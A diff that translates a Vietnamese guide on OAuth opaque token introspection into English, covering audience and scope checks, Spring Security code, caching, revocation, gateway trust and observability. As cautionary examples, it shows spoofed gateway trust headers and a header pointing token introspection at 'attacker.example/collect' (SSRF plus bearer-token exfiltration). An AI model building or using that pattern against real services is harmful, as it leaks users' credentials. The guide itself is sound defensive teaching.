+4. **Returning only necessary metadata** per RS permissions; avoid leaking PII, inactive tokens, or overly broad claims.
+5. **Protecting queries** with TLS, rate limiting, auditing, and token-store management.
+6. **Returning the right schema**, never returning `active` as a string or defaulting to `true` on database errors.
 
-Ví dụ policy:
+Example policy:
 
 ~~~text
 orders-rs:
-    được introspect token dành cho Orders
+    may introspect tokens intended for Orders
 
 payments-rs:
-    được introspect token dành cho Payments
+    may introspect tokens intended for Payments
 
 unregistered-caller:
-    không được dùng introspection endpoint
+    not permitted to use the introspection endpoint
 ~~~
 
-### Active=false bảo vệ thông tin
+### `active=false` Protects Information
 
-Nếu token không tồn tại hoặc không được phép tiết lộ cho caller, AS có thể trả JSON chỉ chứa active=false. Đừng cung cấp username, client_id, scopes hay nguyên nhân chi tiết cho token inactive; điều đó có thể tạo **token enumeration oracle**.
+If a token does not exist or is not permitted to be disclosed to the caller, the AS can return JSON containing only `active=false`. Do not provide `username`, `client_id`, scopes, or detailed reasons for inactive tokens; doing so can create a **token enumeration oracle**.
 
-### Token store
+### Token Store
 
-AS có thể lưu **lookup identifier/hash của opaque token entropy cao** thay vì lưu nhiều bản plaintext. Cần quản lý index, token uniqueness, lifecycle, cleanup và token revocation. Không log token raw trong database query/debug.
+The AS can store a **lookup identifier/hash of high-entropy opaque tokens** instead of multiple plaintext copies. It must manage indexes, token uniqueness, lifecycle, cleanup, and token revocation. Never log raw tokens in database queries or debug logs.
 
-## 13. Pseudocode cho introspection endpoint phía AS
+## 13. Pseudocode for an AS-Side Introspection Endpoint
 
 ~~~text
 function introspect(request):
@@ -511,11 +511,11 @@ function introspect(request):
     })
 ~~~
 
-**Pseudocode không phải AS production.** Ngoài active, các trường có thể được bỏ nếu không có dữ liệu hoặc caller không được xem. AS phải bảo vệ client authentication, replay/rate limits, DB errors, privacy policy và token lifecycle theo kiến trúc.
+**Pseudocode is not a production AS.** Aside from `active`, fields may be omitted if data is unavailable or the caller is not allowed to see them. The AS must protect client authentication, replay/rate limits, DB errors, privacy policies, and token lifecycle according to its architecture.
 
-Một caller không đủ quyền không được lấy lý do nội bộ cụ thể khiến token bị vô hiệu.
+An insufficiently privileged caller must not receive specific internal reasons why a token is invalid.
 
-## 14. Pseudocode authorization tại Orders API
+## 14. Authorization Pseudocode at the Orders API
 
 ~~~text
 function getOrder(request):
@@ -561,18 +561,18 @@ function getOrder(request):
     return safeOrderRepresentation(order)
 ~~~
 
-Các điều kiện chính:
+Key conditions:
 
-- **audience** được so chính xác với resource identifier đáng tin.
-- **scope** được parse thành tập giá trị, không kiểm substring.
-- **sub** có thể là user hoặc service principal, tùy grant/profile.
-- **tenant** phải được đối chiếu với dữ liệu thực, không chỉ từ X-Tenant-Id do caller tự điền.
-- **token_type_hint không phải chứng cứ** và không thay trường token type/profile.
-- Không lấy AS endpoint hay expected audience từ request Internet.
+- **audience** is matched exactly against a trusted resource identifier.
+- **scope** is parsed into a set of values, not substring-checked.
+- **sub** can be a user or service principal, depending on the grant/profile.
+- **tenant** must be verified against actual data, not solely from a caller-supplied `X-Tenant-Id`.
+- **`token_type_hint` is not proof** and does not replace the token type/profile field.
+- Never take the AS endpoint or expected audience from an Internet request.
 
-## 15. Java/Spring Security: cấu hình opaque token introspection
+## 15. Java/Spring Security: Configuring Opaque Token Introspection
 
-Spring Security Resource Server có giao diện **OpaqueTokenIntrospector** để gọi AS và nhận principal từ kết quả introspection.
+Spring Security Resource Server provides the **OpaqueTokenIntrospector** interface to call the AS and obtain a principal from the introspection result.
 
 ~~~java
 import org.springframework.context.annotation.Bean;
@@ -591,7 +591,7 @@ public class OrdersOpaqueTokenSecurity {
 
     @Bean
     OpaqueTokenIntrospector tokenIntrospector() {
-        // Demo: nạp credential từ secret manager/config an toàn.
+        // Demo: load credentials from a secret manager/secure config.
         String rsClientId = System.getenv("ORDERS_RS_CLIENT_ID");
         String rsSecret = System.getenv("ORDERS_RS_INTROSPECTION_SECRET");
 
@@ -620,20 +620,20 @@ public class OrdersOpaqueTokenSecurity {
 }
 ~~~
 
-### Giới hạn của ví dụ
+### Limitations of This Example
 
-- Đây là ví dụ **kiến trúc**, chưa phải Resource Server production đầy đủ.
-- Một số constructors/classes có thể thay đổi hoặc deprecated tùy phiên bản Spring Security; khi triển khai dùng API thực tế của dự án.
-- **audience, issuer, token type, exp/nbf** vẫn cần validator/hợp đồng metadata đáng tin. Không mặc định chỉ bật introspection đã kiểm đầy đủ các điều kiện của API.
-- Scope phải được ánh xạ đúng **GrantedAuthority**, và authorization rule cần kiểm method/route/tenant cụ thể.
-- Client secret phải ở secret manager, xoay vòng, không commit hoặc log.
-- Thêm HTTP timeout, TLS/certificate validation, connection pooling, rate limits và cache policy.
-- Nếu dùng DPoP/mTLS-bound AT, cần proof validation ở RS/gateway.
-- Phân biệt lỗi AS 401/503 với **active=false**, fail closed đúng cách.
+- This is an **architectural** example, not a complete production Resource Server.
+- Some constructors/classes may change or be deprecated depending on the Spring Security version; use the project's actual API when implementing.
+- **audience, issuer, token type, and exp/nbf** still require validators or a trusted metadata contract. Do not assume enabling introspection alone checks all API conditions.
+- Scopes must map properly to **GrantedAuthority**, and authorization rules must check specific methods, routes, and tenants.
+- Client secrets must reside in a secret manager, be rotated, and never be committed or logged.
+- Add HTTP timeouts, TLS/certificate validation, connection pooling, rate limits, and a cache policy.
+- If using DPoP/mTLS-bound ATs, proof validation is required at the RS/gateway.
+- Distinguish AS 401/503 errors from **`active=false`**, failing closed properly.
 
-## 16. Java: kiểm audience trên metadata introspection
+## 16. Java: Checking Audience on Introspection Metadata
 
-Dưới đây là **wrapper quanh introspector đã đáng tin**, không tự làm HTTP call. Nó chặn opaque token không dành cho Orders.
+Below is a **wrapper around an already-trusted introspector** that makes no HTTP calls itself. It blocks opaque tokens not intended for Orders.
 
 ~~~java
 import java.util.Collection;
@@ -677,7 +677,7 @@ public final class OrdersAudienceIntrospector
 }
 ~~~
 
-Một cách kết nối (mã minh họa):
+One way to wire it (illustrative code):
 
 ~~~java
 OpaqueTokenIntrospector delegate =
@@ -691,13 +691,13 @@ OpaqueTokenIntrospector forOrders =
         new OrdersAudienceIntrospector(delegate);
 ~~~
 
-**Wrapper chỉ kiểm aud**, không kiểm issuer, token type, scope hay business permission. Ví dụ cho phép aud là string hoặc collection có chứa Orders; nếu contract yêu cầu **single-audience**, phải từ chối collection có nhiều audiences. Trường aud thiếu cũng phải bị từ chối theo policy.
+**The wrapper only checks `aud`**; it does not check issuer, token type, scope, or business permissions. The example allows `aud` as a string or a collection containing Orders; if the contract requires a **single-audience**, reject collections with multiple audiences. Missing `aud` fields must also be rejected per policy.
 
-Không dùng wrapper trên JSON metadata do client HTTP tự khai. **Delegate phải xác minh kết quả introspection thực sự đến từ AS đáng tin**.
+Do not apply the wrapper to JSON metadata self-reported by an HTTP client. **The delegate must verify that the introspection result genuinely came from a trusted AS.**
 
-## 17. Introspection của service token và phân quyền multi-tenant
+## 17. Service Token Introspection and Multi-Tenant Authorization
 
-Một response có thể là:
+A response may look like:
 
 ~~~json
 {
@@ -710,11 +710,11 @@ Một response có thể là:
 }
 ~~~
 
-Nó có thể là access token của **client_credentials grant**, không phải ID của user đang login.
+This may be an access token from the **`client_credentials` grant**, not a logged-in user's ID.
 
-Nếu endpoint đòi End-User duyệt đơn, active=true/aud đúng vẫn **không đủ**. RS cần kiểm principal type, scope orders:approve, permission theo tenant và các quy tắc nghiệp vụ như separation of duties.
+If an endpoint requires an End-User to approve an order, `active=true` and a matching `aud` are still **insufficient**. The RS must check principal type, the `orders:approve` scope, tenant permissions, and business rules such as separation of duties.
 
-Ví dụ worker chỉ được đọc tenant-blue nhưng request dữ liệu tenant-green:
+For example, a worker permitted to read only `tenant-blue` requests `tenant-green` data:
 
 ~~~http
 GET /api/tenants/tenant-green/orders HTTP/1.1
@@ -722,46 +722,46 @@ Host: orders.example.test
 Authorization: Bearer EXAMPLE_OPAQUE_ACCESS_TOKEN
 ~~~
 
-RS phải xác định tenant thật của tài nguyên và đánh giá quyền của principal. Không tin hoàn toàn path hoặc X-Tenant-Id do client tự điền.
+The RS must determine the true tenant of the resource and evaluate the principal's permissions. Do not fully trust the path or a client-supplied `X-Tenant-Id`.
 
-Một subject identifier cần được diễn giải theo **issuer và principal type**; không tự đồng nhất service có sub=admin với một End-User admin.
+A subject identifier must be interpreted according to the **issuer and principal type**; do not conflate a service with `sub=admin` with an End-User admin.
 
-## 18. Token type và principal mapping không được suy diễn
+## 18. Token Type and Principal Mapping Must Not Be Inferred
 
-Các token khác nhau có thể cùng được AS lưu trong token store. Một refresh token vẫn có thể được AS nhận diện, nhưng **Resource Server không được chấp nhận RT làm access token**.
+Different tokens may be stored together in the AS token store. A refresh token may still be recognized by the AS, yet **a Resource Server must never accept an RT as an access token**.
 
-Nếu introspection metadata không cung cấp đủ dữ liệu để phân biệt token type theo contract, RS cần cơ chế xác minh bổ sung hoặc từ chối. token_type_hint từ request **không thay bằng chứng loại token**.
+If introspection metadata does not provide enough data to distinguish token types per the contract, the RS needs additional verification mechanisms or must reject. `token_type_hint` from the request **does not replace token-type evidence**.
 
-Tương tự:
+Similarly:
 
-- **ID token OIDC** dành cho client/Relying Party, không phải Bearer AT của Orders API.
-- **Access token** dành cho API theo aud.
-- **Refresh token** chỉ dùng tại AS token endpoint theo grant.
-- **Service access token** không mặc định mang End-User identity.
+- An **OIDC ID token** is for the client/Relying Party, not a Bearer AT for the Orders API.
+- An **access token** is for the API matching `aud`.
+- A **refresh token** is used only at the AS token endpoint per grant.
+- A **service access token** does not implicitly carry an End-User identity.
 
-Một JWT token có chữ ký đúng cũng không tự trở thành access token cho mọi API nếu type/audience sai. Quy tắc phân tách mục đích phải được áp nhất quán cho token opaque qua introspection.
+Even a validly signed JWT does not automatically become an access token for every API if its type or audience is wrong. Purpose-separation rules must be applied consistently to opaque tokens via introspection.
 
-## 19. Cache introspection: hiệu năng và độ mới trạng thái
+## 19. Introspection Caching: Performance vs. State Freshness
 
-Với opaque token, một RS có thể cần network round-trip đến AS ở mỗi request. Khi tải lớn, điều này tăng latency, phụ thuộc availability của AS và áp lực lên token store.
+With opaque tokens, an RS may require a network round-trip to the AS on every request. Under high load, this increases latency, AS availability dependency, and pressure on the token store.
 
-**Cache introspection** có thể giảm chi phí nhưng tạo **cửa sổ chấp nhận trạng thái cũ**.
+**Introspection caching** can reduce costs but introduces a **window of accepting stale state**.
 
-### Ví dụ revoke trong thời gian cache
+### Example of Revocation During Cache Lifetime
 
 ~~~text
-10:00:00  RS introspect T, AS trả active=true, exp còn 10 phút.
-10:00:10  RS cache kết quả với TTL 90 giây.
-10:00:30  AS revoke T.
-10:01:00  RS có thể còn dùng cached active=true.
-10:01:40  Cache hết hạn; lần introspect mới trả active=false.
+10:00:00  RS introspects T, AS returns active=true, exp in 10 minutes.
+10:00:10  RS caches result with 90-second TTL.
+10:00:30  AS revokes T.
+10:01:00  RS may still use cached active=true.
+10:01:40  Cache expires; next introspection returns active=false.
 ~~~
 
-Nếu request có tác động tài chính lớn, 90 giây chậm phản ánh revocation có thể **không chấp nhận được**. Với một API dữ liệu ít nhạy cảm, tổ chức có thể chọn TTL khác dựa trên risk/SLA.
+If a request has high financial impact, a 90-second delay in reflecting revocation may be **unacceptable**. For a low-sensitivity data API, an organization might choose a different TTL based on risk/SLA.
 
-### Giới hạn TTL cache
+### Bounding Cache TTL
 
-Một công thức khái niệm:
+A conceptual formula:
 
 ~~~text
 cacheExpiry = min(
@@ -770,18 +770,18 @@ cacheExpiry = min(
 )
 ~~~
 
-Chỉ có thể dùng công thức khi exp có mặt và được hiểu đúng. Ngoài ra cần:
+This formula can only be used when `exp` is present and properly understood. In addition, you must:
 
-- Giới hạn độ trễ tối đa cho token revocation và client/grant disable.
-- Không cache vĩnh viễn response thiếu exp khi hợp đồng bắt buộc exp.
-- Tách cache theo **issuer, token identity và Resource Server caller context**.
-- Không dùng kết quả do AS trả riêng cho Payments RS để cho Orders RS.
-- Giữ metadata cache an toàn: có thể chứa sub/PII và scope.
-- Có eviction, max-size, rate limits, concurrency và metrics rõ ràng.
+- Bound maximum latency for token revocation and client/grant disabling.
+- Never cache responses missing `exp` indefinitely when the contract requires `exp`.
+- Partition the cache by **issuer, token identity, and Resource Server caller context**.
+- Never use a result returned by the AS specifically for Payments RS for Orders RS.
+- Secure cached metadata: it may contain `sub`/PII and scopes.
+- Have explicit eviction, max-size, rate limits, concurrency controls, and metrics.
 
-### Cache key sai có thể gây lộ quyền
+### Wrong Cache Keys Can Leak Access
 
-Sai:
+Wrong:
 
 ~~~text
 cacheKey = clientId
@@ -789,31 +789,31 @@ cacheKey = token.substring(0, 4)
 cacheKey = token_type_hint
 ~~~
 
-Tốt hơn là key dựa trên token chính xác hoặc fingerprint **chống collision**, issuer và RS disclosure context, cùng policy version khi ảnh hưởng kết quả.
+It is better to base the key on the exact token or a **collision-resistant** fingerprint, issuer, RS disclosure context, and policy version when it affects the result.
 
-Dùng HMAC fingerprint có khóa nội bộ cho telemetry có thể tránh ghi raw token vào logs; không lưu token plaintext trong labels hoặc error messages.
+Using an HMAC fingerprint with an internal key for telemetry can avoid writing raw tokens to logs; do not store plaintext tokens in labels or error messages.
 
-### Negative cache và lỗi AS
+### Negative Caching and AS Errors
 
-Cache active=false ngắn có thể giúp chống token enumeration/rate abuse, nhưng không được nhầm:
+Briefly caching `active=false` can help mitigate token enumeration/rate abuse, but do not confuse:
 
-- **active=false** là một response hợp lệ từ AS.
-- **timeout/HTTP 503/HTTP 401 caller failure** là lỗi xác minh hoặc vận hành, không phải chứng cứ token inactive.
+- **`active=false`** is a valid response from the AS.
+- **timeout/HTTP 503/HTTP 401 caller failure** is a verification or operational error, not proof of an inactive token.
 
-Không lưu HTTP 503 thành active=true hay tự bật bypass authentication khi AS quá tải.
+Never cache HTTP 503 as `active=true` or automatically enable authentication bypass when the AS is overloaded.
 
-### Single-flight và circuit breaker
+### Single-Flight and Circuit Breaker
 
-Nếu cùng token được dùng cho 100 request đồng thời khi cache trống, RS có thể gom các introspection calls theo cùng **token/context**. Nhưng không dùng token khác để thay và không kéo dài cache quá policy. Circuit breaker phải bảo vệ availability mà vẫn **fail closed về quyền**.
+If the same token is used across 100 concurrent requests while the cache is cold, the RS can coalesce introspection calls for the same **token/context**. However, do not substitute a different token and do not extend cache lifetimes beyond policy. A circuit breaker must protect availability while still **failing closed on authorization**.
 
-## 20. Revocation, TTL và trạng thái động
+## 20. Revocation, TTL, and Dynamic State
 
-**RFC 7009 OAuth Token Revocation** cung cấp giao thức thu hồi token trong những ngữ cảnh hỗ trợ. Một AS cũng có thể làm token inactive khi:
+**RFC 7009 OAuth Token Revocation** provides a protocol for revoking tokens in supported contexts. An AS can also render a token inactive when:
 
-- Client bị vô hiệu/credential bị khóa.
-- Grant bị thu hồi.
-- RT family bị revoke theo security policy.
-- Token hết hạn, bị đánh dấu compromised hoặc không còn thỏa state policy.
+- The client is disabled or its credentials are locked.
+- The grant is revoked.
+- An RT family is revoked per security policy.
+- The token expires, is marked compromised, or no longer meets state policy.
 
 ~~~mermaid
 sequenceDiagram
@@ -824,33 +824,33 @@ sequenceDiagram
     C->>RS: Bearer token T
     RS->>AS: Introspect T
     AS-->>RS: active=true
-    RS->>RS: Cache kết quả theo TTL
-    C->>AS: Revoke T theo quyền/policy
+    RS->>RS: Cache result per TTL
+    C->>AS: Revoke T per permission/policy
     AS-->>C: Revocation response
-    C->>RS: Thử dùng T lần nữa
-    Note over RS: Cache cũ có thể còn active=true
-    RS->>AS: Introspect sau TTL hoặc invalidation
+    C->>RS: Attempt to reuse T
+    Note over RS: Old cache may still hold active=true
+    RS->>AS: Introspect after TTL or invalidation
     AS-->>RS: active=false
     RS-->>C: 401 invalid_token
 ~~~
 
-**Introspection làm trạng thái token có thể được kiểm tập trung, nhưng không bảo đảm thu hồi tức thì tại RS nếu có cache hoặc replication lag.**
+**Introspection makes token state centrally checkable, but it does not guarantee immediate revocation at the RS if caching or replication lag exists.**
 
-### JWT offline so với opaque online
+### Offline JWT vs. Online Opaque
 
-Một RS kiểm JWT hoàn toàn offline thường dựa vào exp và cơ chế riêng để cập nhật trạng thái. Với opaque token, RS hỏi AS có thể biết revoke gần thời gian thực hơn, **nhưng độ trễ phụ thuộc mỗi lần kiểm và cache**.
+An RS verifying JWTs completely offline typically relies on `exp` and separate mechanisms for state updates. With opaque tokens, an RS querying the AS can learn about revocations closer to real time, **though latency depends on each check and caching**.
 
-Không khẳng định opaque luôn bị revoke tức thì hay JWT không thể revoke; cả hai phụ thuộc kiến trúc.
+Do not claim opaque tokens are always revoked instantaneously or that JWTs cannot be revoked; both depend on the architecture.
 
-### Rights changed after token issued
+### Rights Changed After Token Issuance
 
-Ngay cả khi AS trả active=true, quyền đọc một Order có thể đã bị thu hồi ở permission store của Orders. RS có thể cần **policy lookup tại request** cho dữ liệu nhạy cảm; metadata scope/role là snapshot theo grant và không thay resource authorization.
+Even when the AS returns `active=true`, permission to read an Order may have been revoked in Orders' permission store. The RS may need a **per-request policy lookup** for sensitive data; scope/role metadata is a grant-time snapshot and does not replace resource authorization.
 
-## 21. Sender-constrained opaque token: còn phải kiểm proof
+## 21. Sender-Constrained Opaque Tokens: Proof Still Required
 
-Một access token có thể được ràng với **DPoP key** hoặc **mTLS client certificate** theo profile.
+An access token can be bound to a **DPoP key** or an **mTLS client certificate** per profile.
 
-Ví dụ metadata mở rộng chứa confirmation:
+Example extended metadata containing confirmation:
 
 ~~~json
 {
@@ -863,44 +863,44 @@ Ví dụ metadata mở rộng chứa confirmation:
 }
 ~~~
 
-Giá trị là minh họa; representation cụ thể phải theo AS/RS/profile.
+Values are illustrative; the exact representation must follow the AS/RS/profile.
 
-**Bản thân cnf không chứng minh caller hiện tại có khóa.** RS phải xác minh proof đi kèm **request này**:
+**`cnf` itself does not prove the current caller holds the key.** The RS must verify the proof accompanying **this request**:
 
-- Với **DPoP (RFC 9449)**: kiểm chữ ký proof, method, URI, thời gian, jti/replay, nonce khi yêu cầu, và key thumbprint gắn token.
-- Với **mTLS certificate-bound AT (RFC 8705)**: kiểm client certificate của TLS channel và binding thumbprint/token theo profile.
-- Với **Bearer token** không sender binding: một bản sao có thể được dùng tại audience đúng trong thời hạn token còn hợp lệ.
+- With **DPoP (RFC 9449)**: verify proof signature, method, URI, timestamps, `jti`/replay, nonce when required, and the key thumbprint bound to the token.
+- With **mTLS certificate-bound ATs (RFC 8705)**: verify the TLS channel's client certificate and binding thumbprint/token per profile.
+- With **Bearer tokens** lacking sender binding: a copy can be used at the valid audience while the token remains valid.
 
-**Introspection trả active=true không thay proof-of-possession.** Audience restriction cũng không thay sender proof; cả hai bảo vệ các khía cạnh khác nhau.
+**Introspection returning `active=true` does not replace proof-of-possession.** Nor does audience restriction replace sender proof; each protects a different aspect.
 
-### Browser/client runtime bị chiếm
+### Compromised Browser/Client Runtime
 
-Ngay cả khi khóa không xuất được, mã độc chạy trong client runtime có thể yêu cầu ứng dụng ký/gửi request. Sender-constraining làm giảm token replay từ bên ngoài, không thay phòng XSS, giới hạn quyền và audit.
+Even when a key cannot be exported, malicious code running inside the client runtime can ask the application to sign/send requests. Sender-constraining reduces external token replay; it does not replace XSS defense, least privilege, and auditing.
 
-## 22. Introspection ở API Gateway và service mesh
+## 22. Introspection at API Gateways and Service Meshes
 
 ~~~mermaid
 flowchart LR
     C["OAuth Client"] -->|"Opaque Bearer token"| G["API Gateway"]
     G -->|"POST /introspect"| AS["Authorization Server"]
     G -->|"Trusted verified context"| O["Orders Service"]
-    G -->|"Route khác"| P["Payments Service"]
+    G -->|"Other route"| P["Payments Service"]
     O --> D[("Orders DB")]
 ~~~
 
-Có hai mô hình:
+There are two models:
 
-**A. Mỗi Resource Server introspect riêng.** Mỗi API kiểm audience/scope/permission của chính nó. Ưu điểm là trust boundary độc lập; nhược điểm là cần phân phối cấu hình và network calls.
+**A. Each Resource Server introspects independently.** Each API checks its own audience/scope/permissions. The advantage is independent trust boundaries; the downside is distributing configuration and extra network calls.
 
-**B. Gateway introspect và truyền context tin cậy.** Chỉ an toàn khi:
+**B. Gateway introspects and forwards trusted context.** Safe only when:
 
-1. Gateway không bị bypass bởi Internet/client chưa tin.
-2. Headers từ bên ngoài được xóa hoặc ghi đè trước khi chuyển nội bộ.
-3. Hop Gateway→Backend được xác thực/bảo vệ bằng mTLS hoặc một phương thức tương đương.
-4. Gateway kiểm **token audience phù hợp logical resource/backend**.
-5. Backend vẫn áp permission theo tenant và resource.
+1. The gateway cannot be bypassed by the Internet or untrusted clients.
+2. External headers are stripped or overwritten before internal forwarding.
+3. The Gateway→Backend hop is authenticated/protected via mTLS or an equivalent method.
+4. The gateway checks that **the token audience matches the logical resource/backend**.
+5. The backend still enforces tenant and resource permissions.
 
-Một client có thể tự gửi:
+A client could send:
 
 ~~~http
 X-Token-Active: true
@@ -909,17 +909,17 @@ X-Token-Audience: orders-api
 X-Authenticated-Subject: admin
 ~~~
 
-**Không được tin những headers đó nếu chúng không xuất phát từ thành phần xác thực đáng tin**. Dù mTLS bảo vệ hop nội bộ, nó không tự sửa token sai audience ở ingress.
+**Never trust those headers unless they originate from a trusted authentication component.** Even if mTLS protects the internal hop, it does not fix a wrong-audience token at ingress.
 
-### Gateway có thể là logical Resource Server
+### A Gateway Can Be a Logical Resource Server
 
-Nếu nhiều backend được tổ chức thành một logical RS, audience có thể thuộc gateway/resource identifier thống nhất theo hợp đồng. Nếu mỗi backend có audience riêng, gateway phải phân biệt route/recipient. **Không suy expected audience từ Host do browser gửi hoặc tên service được ghép chuỗi tùy tiện**.
+If multiple backends are organized as one logical RS, the audience may belong to a unified gateway/resource identifier by contract. If each backend has its own audience, the gateway must distinguish routes/recipients. **Never infer the expected audience from a browser-sent `Host` header or arbitrary service-name string concatenation.**
 
-## 23. Multi-issuer, metadata discovery và SSRF
+## 23. Multi-Issuer, Metadata Discovery, and SSRF
 
-Một Orders API có thể phải hỗ trợ nhiều issuer, nhưng opaque token không nhất thiết tự công bố issuer ở dạng RS được tin tưởng.
+An Orders API may have to support multiple issuers, yet an opaque token does not necessarily advertise its issuer in a form the RS trusts.
 
-Một cách sai:
+A wrong approach:
 
 ~~~text
 for every configuredAuthorizationServer:
@@ -928,34 +928,34 @@ for every configuredAuthorizationServer:
         accept token
 ~~~
 
-Cách này làm **rò rỉ credential** sang AS không phải issuer và có thể vi phạm trust boundary.
+This **leaks credentials** to AS instances that did not issue the token and can violate trust boundaries.
 
-Phương án an toàn hơn:
+Safer options:
 
-- Xác định expected issuer từ **client registration/trust context** hoặc một cơ chế token routing được thiết kế/kiểm soát.
-- Không dùng token prefix tùy ý hoặc header do client gửi làm nguồn tin cậy nếu attacker có thể điều khiển.
-- Lấy introspection endpoint từ **metadata của issuer đã được cấu hình tin cậy**, không từ token.
-- Tách API/trust domains nếu không thể quyết định issuer an toàn.
-- Dùng credential introspection riêng cho từng issuer/RS.
-- Giới hạn điều kiện tiếp nhận token theo issuer, audience, token profile và client allowlist.
+- Determine the expected issuer from **client registration/trust context** or a designed/controlled token routing mechanism.
+- Do not use arbitrary token prefixes or client-sent headers as trusted sources if an attacker can control them.
+- Obtain the introspection endpoint from **trusted, configured issuer metadata**, not from the token.
+- Separate APIs/trust domains if the issuer cannot be determined safely.
+- Use dedicated introspection credentials per issuer/RS.
+- Constrain token acceptance conditions by issuer, audience, token profile, and client allowlist.
 
-### SSRF + credential exfiltration
+### SSRF + Credential Exfiltration
 
-Đặc biệt không xây:
+Specifically, never build:
 
 ~~~text
 POST /api/orders
 Authorization: Bearer T
 X-Introspection-Url: https://attacker.example/collect
 
-RS -> POST token T đến header URI do attacker chỉ định
+RS -> POST token T to the attacker-specified header URI
 ~~~
 
-URI introspection do client chỉ định có thể vừa tạo **SSRF**, vừa gửi raw Bearer token tới host của attacker. Mọi AS endpoint phải được chọn từ registry/configuration đáng tin.
+A client-specified introspection URI can both cause **SSRF** and send the raw Bearer token to an attacker's host. Every AS endpoint must be chosen from a trusted registry/configuration.
 
-## 24. Error handling và observability
+## 24. Error Handling and Observability
 
-Các sự kiện vận hành nên tách rõ:
+Operational events should be clearly separated:
 
 ~~~text
 INTROSPECTION_ACTIVE
@@ -972,37 +972,37 @@ INTROSPECTION_REVOKE_LAG
 INTROSPECTION_SENDER_PROOF_INVALID
 ~~~
 
-Đây là ví dụ tên metric/event, không phải thuật ngữ bắt buộc của RFC.
+These are example metric/event names, not mandatory RFC terms.
 
-### Điều nên quan sát
+### What to Observe
 
-- p50/p95/p99 latency của AS introspection.
-- Tỷ lệ active=false, aud/scope mismatch.
-- HTTP 401/403 của RS credentials với AS.
+- p50/p95/p99 latency of AS introspection.
+- Rates of `active=false`, `aud`/scope mismatches.
+- HTTP 401/403 of RS credentials against the AS.
 - Timeouts, 5xx, TLS/certificate failures.
-- Cache hit rate, cache age, token expiry gần đến.
-- Khoảng trễ revocation giữa AS và RS.
-- Quy mô introspection calls theo từng RS để phát hiện abuse.
+- Cache hit rate, cache age, approaching token expiry.
+- Revocation lag between the AS and RS.
+- Introspection call volume per RS to detect abuse.
 
-### Đừng log raw token hoặc PII không cần thiết
+### Do Not Log Raw Tokens or Unnecessary PII
 
-Ẩn hoặc redact:
+Mask or redact:
 
-- Header **Authorization: Bearer** từ client.
-- Form body **token** gửi AS.
-- Introspection secret/private key.
-- Full introspection response chứa sub, username hoặc metadata cá nhân.
-- Query parameters hoặc tracing baggage chứa access token.
+- Client **Authorization: Bearer** header.
+- Form body **token** sent to the AS.
+- Introspection secrets/private keys.
+- Full introspection responses containing `sub`, `username`, or personal metadata.
+- Query parameters or tracing baggage containing access tokens.
 
-Nếu cần ghép sự kiện, dùng random request correlation ID hoặc **HMAC token fingerprint** có khóa/retention phù hợp; không đưa token nguyên văn vào logs hoặc metric labels.
+If event correlation is needed, use a random request correlation ID or a keyed/retention-controlled **HMAC token fingerprint**; never put verbatim tokens in logs or metric labels.
 
-### Retry có giới hạn, tuyệt đối không fail-open
+### Bounded Retries, Never Fail-Open
 
-Timeout có thể được xử lý bằng bounded retry/backoff/circuit breaker theo SLO. Nhưng **không bypass token validation khi AS chậm**. Nếu có cache còn hạn theo policy, hành vi khi AS outage phải được định nghĩa trước và tuân SLA rủi ro; không tái sử dụng entry quá hạn vô thời hạn.
+Timeouts can be handled with bounded retries/backoff/circuit breakers per SLO. However, **never bypass token validation when the AS is slow**. If a non-expired policy-compliant cache entry exists, AS outage behavior must be predefined and follow the risk SLA; never reuse expired entries indefinitely.
 
-## 25. Tình huống thực tế: Orders token gửi nhầm Payments API
+## 25. Practical Scenario: Orders Token Sent by Mistake to Payments API
 
-AS phát opaque token T cho reporting-worker:
+The AS issues opaque token T to `reporting-worker`:
 
 ~~~text
 token = opaque-T
@@ -1012,13 +1012,13 @@ scope = orders:read
 active = true
 ~~~
 
-### Bước 1 — Dùng tại Orders API
+### Step 1 — Used at Orders API
 
-Orders introspect T, nhận active=true với aud=Orders. Nó kiểm scope orders:read và quyền tenant/bản ghi. Nếu đạt, có thể trả dữ liệu.
+Orders introspects T and receives `active=true` with `aud=Orders`. It checks the `orders:read` scope and tenant/record permissions. If satisfied, it can return data.
 
-### Bước 2 — Token T bị chuyển sang Payments
+### Step 2 — Token T Is Forwarded to Payments
 
-Client hoặc một service cấu hình sai gửi T tới Payments:
+A client or misconfigured service sends T to Payments:
 
 ~~~http
 POST /api/payments/reconcile HTTP/1.1
@@ -1026,64 +1026,64 @@ Host: payments.example.test
 Authorization: Bearer EXAMPLE_OPAQUE_T
 ~~~
 
-Payments introspect, AS vẫn có thể trả **active=true** vì T chưa bị revoke. Nếu Payments chỉ kiểm active, đây là **lỗ hổng token substitution xuyên API**.
+Payments introspects, and the AS may still return **`active=true`** because T has not been revoked. If Payments only checks `active`, this is a **cross-API token substitution vulnerability**.
 
-**Hành vi đúng:** Payments từ chối do **aud=Orders**, đồng thời scope không phù hợp Payments.
+**Correct behavior:** Payments rejects because **`aud=Orders`**, and the scope does not match Payments.
 
-### Bước 3 — T bị revoke
+### Step 3 — T Is Revoked
 
-AS revoke T nhưng Orders còn cache active=true trong giới hạn TTL. Hệ thống cần SLA để phản ánh revoke; không mô tả cache active là bảo đảm chính sách hiện tại.
+The AS revokes T, but Orders still caches `active=true` within its TTL limit. The system needs an SLA to reflect revocations; never describe cached `active` as a guarantee of current policy.
 
-### Bước 4 — AS outage
+### Step 4 — AS Outage
 
-AS trả 503 hoặc timeout. Nếu không có cache hợp lệ theo policy, Orders/Payments không thể xác minh T nên **không thực hiện request**. Nên trả lỗi vận hành phù hợp, không coi T hợp lệ.
+The AS returns 503 or times out. Without a valid policy-compliant cache entry, Orders/Payments cannot verify T and **must not execute the request**. Return an appropriate operational error rather than treating T as valid.
 
-### Bước 5 — Phát hiện lỗi qua audit
+### Step 5 — Detecting Misconfiguration via Audit
 
-Metrics cho thấy nhiều **AUDIENCE_MISMATCH** ở Payments. Đội vận hành rà soát token forwarding, gateway trust headers và cache key, thay vì **tắt kiểm audience** để request qua.
+Metrics show many **`AUDIENCE_MISMATCH`** events at Payments. Operations reviews token forwarding, gateway trust headers, and cache keys instead of **disabling audience checks** to let requests through.
 
-## 26. Negative tests cho introspection endpoint
+## 26. Negative Tests for the Introspection Endpoint
 
-| Ca kiểm thử | Thiết lập | Kết quả mong đợi |
+| Test Case | Setup | Expected Result |
 | --- | --- | --- |
-| **Active đúng** | Opaque AT Orders còn hạn, aud/scope đúng. | RS kiểm tiếp quyền nghiệp vụ. |
-| **Token không tồn tại** | Gửi token ngẫu nhiên. | AS trả active=false, RS từ chối. |
-| **Token bị revoke** | Token đã bị thu hồi. | active=false sau cập nhật trạng thái theo policy. |
